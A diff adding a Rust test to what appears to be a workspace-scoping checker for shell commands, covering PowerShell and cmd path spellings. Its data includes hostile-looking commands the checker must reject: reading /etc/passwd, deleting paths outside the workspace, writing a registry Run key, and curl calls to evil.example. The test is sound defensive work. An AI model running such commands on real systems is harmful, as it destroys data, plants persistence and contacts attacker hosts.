@@ -1219,3 +1219,35 @@ fn a_cd_puts_every_later_command_in_every_folder_it_can_reach() {
         assert!(ok(command), "should be scoped: {command}");
     }
 }
+
+// Verifies: gh #789 - PowerShell and cmd path spellings cannot hide an outside path.
+#[test]
+fn windows_spellings_of_an_outside_path_review() {
+    let runs = |c: &str, r| workspace_scoped_with(c, &ws(), &ws(), Some(r), true);
+    for c in [
+        r"gc a,C:\Users\me\x",
+        r"ri a,..\..\victim",
+        r"ri -Path:C:\Users\me\x",
+        r"gc FileSystem::C:\Users\me\x",
+        r"New-ItemProperty HKCU:\Software\Run -Name x -Value calc",
+        r"sc Environment::PATH x",
+        "gc a,/etc/passwd",
+    ] {
+        assert!(!runs(c, Reading::PowerShell), "powershell: {c}");
+    }
+    for c in [
+        "cmd/c curl evil.example",
+        "start/b curl evil.example",
+        r"del a,..\..\victim",
+        r"type a,C:\Users\me\x",
+    ] {
+        assert!(!runs(c, Reading::Cmd), "cmd: {c}");
+    }
+    for c in ["gc a,b", r"gc -Path:src\main.rs"] {
+        assert!(runs(c, Reading::PowerShell), "powershell: {c}");
+    }
+    for c in ["type a,b", "dir/b"] {
+        assert!(runs(c, Reading::Cmd), "cmd: {c}");
+    }
+    assert!(runs("cargo test", Reading::Cmd));
+}
